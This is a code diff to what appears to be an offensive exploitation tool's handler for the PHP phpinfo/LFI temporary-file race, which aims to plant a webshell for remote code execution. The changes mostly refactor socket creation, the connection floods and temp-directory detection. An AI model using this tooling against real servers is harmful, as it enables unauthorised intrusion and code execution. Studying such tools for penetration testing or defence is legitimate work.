@@ -7,7 +7,7 @@ import re
 import socket
 import base64
 import threading
-from lib.connection import SSL_CONTEXT
+from lib.connection import SSL_CONTEXT, create_socket
 from lib.os_shell.base import BaseRceHandler
 from lib.logger import random_string
 
@@ -31,11 +31,13 @@ class PhpinfoRaceHandler(BaseRceHandler):
 
     def _detect_tmp_dir(self):
         payload = self.finding.payload or ''
-        if '/' in payload:
-            d = payload.rsplit('/', 1)[0]
-            if d:
-                return d
-        return None
+        if '/' not in payload:
+            return None
+        clean = re.sub(r'^(\.\.[/\\])+', '', payload)
+        if not clean.startswith('/') and not re.match(r'^[A-Za-z]:[\\/]', clean):
+            clean = '/' + clean
+        d = clean.rsplit('/', 1)[0]
+        return d if d else None
 
     def setup(self):
         from lib.techniques.race_condition import RaceConditionTechnique
@@ -58,12 +60,15 @@ class PhpinfoRaceHandler(BaseRceHandler):
         else:
             shell_dirs = list(self.SHELL_DIRS_LINUX)
 
-        tmp_dir = self._detect_tmp_dir()
-        if tmp_dir and tmp_dir not in shell_dirs:
-            shell_dirs.insert(0, tmp_dir)
-        elif tmp_dir and tmp_dir in shell_dirs:
-            shell_dirs.remove(tmp_dir)
-            shell_dirs.insert(0, tmp_dir)
+        if cfg.tmp_dir:
+            shell_dirs = [cfg.tmp_dir]
+        else:
+            tmp_dir = self._detect_tmp_dir()
+            if tmp_dir and tmp_dir not in shell_dirs:
+                shell_dirs.insert(0, tmp_dir)
+            elif tmp_dir and tmp_dir in shell_dirs:
+                shell_dirs.remove(tmp_dir)
+                shell_dirs.insert(0, tmp_dir)
 
         for func_name in self._get_available_exec_funcs():
             webshell_code = self._php_webshell(
@@ -287,9 +292,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
         lfi_conns = []
         for _ in range(rc.LFI_THREADS):
             try:
-                s = socket.create_connection(
-                    (target.domain, target.port),
-                    timeout=cfg.timeout)
+                s = create_socket(
+                    target.domain, target.port,
+                    timeout=cfg.timeout,
+                    target_is_ssl=(target.protocol == 'https'))
                 if target.protocol == 'https':
                     s = SSL_CONTEXT.wrap_socket(
                         s, server_hostname=target.domain)
@@ -300,14 +306,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
             return False
 
         try:
-            phpinfo_conn = socket.create_connection(
-                (parsed.domain, parsed.port),
-                timeout=cfg.timeout)
-            try:
-                phpinfo_conn.setsockopt(
-                    socket.SOL_SOCKET, socket.SO_RCVBUF, 1024)
-            except OSError:
-                pass
+            phpinfo_conn = create_socket(
+                parsed.domain, parsed.port,
+                timeout=cfg.timeout, rcvbuf=1024,
+                target_is_ssl=(parsed.protocol == 'https'))
             if parsed.protocol == 'https':
                 phpinfo_conn = SSL_CONTEXT.wrap_socket(
                     phpinfo_conn, server_hostname=parsed.domain)
@@ -366,9 +368,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
         lfi_conns = []
         for _ in range(rc.LFI_THREADS_FLOOD):
             try:
-                s = socket.create_connection(
-                    (target.domain, target.port),
-                    timeout=cfg.timeout)
+                s = create_socket(
+                    target.domain, target.port,
+                    timeout=cfg.timeout,
+                    target_is_ssl=(target.protocol == 'https'))
                 if target.protocol == 'https':
                     s = SSL_CONTEXT.wrap_socket(
                         s, server_hostname=target.domain)
@@ -379,9 +382,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
             return False
 
         try:
-            phpinfo_conn = socket.create_connection(
-                (parsed.domain, parsed.port),
-                timeout=cfg.timeout)
+            phpinfo_conn = create_socket(
+                parsed.domain, parsed.port,
+                timeout=cfg.timeout,
+                target_is_ssl=(parsed.protocol == 'https'))
             if parsed.protocol == 'https':
                 phpinfo_conn = SSL_CONTEXT.wrap_socket(
                     phpinfo_conn, server_hostname=parsed.domain)
@@ -438,9 +442,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
         lfi_conns = []
         for _ in range(lfi_count):
             try:
-                s = socket.create_connection(
-                    (target.domain, target.port),
-                    timeout=cfg.timeout)
+                s = create_socket(
+                    target.domain, target.port,
+                    timeout=cfg.timeout,
+                    target_is_ssl=(target.protocol == 'https'))
                 if target.protocol == 'https':
                     s = SSL_CONTEXT.wrap_socket(
                         s, server_hostname=target.domain)
@@ -453,9 +458,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
         flood_conns = []
         for _ in range(flood_count):
             try:
-                s = socket.create_connection(
-                    (parsed.domain, parsed.port),
-                    timeout=cfg.timeout)
+                s = create_socket(
+                    parsed.domain, parsed.port,
+                    timeout=cfg.timeout,
+                    target_is_ssl=(parsed.protocol == 'https'))
                 if parsed.protocol == 'https':
                     s = SSL_CONTEXT.wrap_socket(
                         s, server_hostname=parsed.domain)
@@ -464,9 +470,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
                 pass
 
         try:
-            phpinfo_conn = socket.create_connection(
-                (parsed.domain, parsed.port),
-                timeout=cfg.timeout)
+            phpinfo_conn = create_socket(
+                parsed.domain, parsed.port,
+                timeout=cfg.timeout,
+                target_is_ssl=(parsed.protocol == 'https'))
             if parsed.protocol == 'https':
                 phpinfo_conn = SSL_CONTEXT.wrap_socket(
                     phpinfo_conn, server_hostname=parsed.domain)
@@ -539,8 +546,9 @@ class PhpinfoRaceHandler(BaseRceHandler):
         # calibrate
         cal_conn = None
         try:
-            cal_conn = socket.create_connection(
-                (parsed.domain, parsed.port), timeout=cfg.timeout)
+            cal_conn = create_socket(
+                parsed.domain, parsed.port, timeout=cfg.timeout,
+                target_is_ssl=(parsed.protocol == 'https'))
             if parsed.protocol == 'https':
                 cal_conn = SSL_CONTEXT.wrap_socket(
                     cal_conn, server_hostname=parsed.domain)
@@ -573,9 +581,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
         try:
             for _ in range(flood_count):
                 try:
-                    s = socket.create_connection(
-                        (parsed.domain, parsed.port),
-                        timeout=cfg.timeout)
+                    s = create_socket(
+                        parsed.domain, parsed.port,
+                        timeout=cfg.timeout,
+                        target_is_ssl=(parsed.protocol == 'https'))
                     if parsed.protocol == 'https':
                         s = SSL_CONTEXT.wrap_socket(
                             s, server_hostname=parsed.domain)
@@ -616,8 +625,9 @@ class PhpinfoRaceHandler(BaseRceHandler):
                 if win_event.is_set():
                     return
                 try:
-                    s = socket.create_connection(
-                        (target.domain, target.port), timeout=8)
+                    s = create_socket(
+                        target.domain, target.port, timeout=8,
+                        target_is_ssl=(target.protocol == 'https'))
                     if target.protocol == 'https':
                         s = SSL_CONTEXT.wrap_socket(
                             s, server_hostname=target.domain)
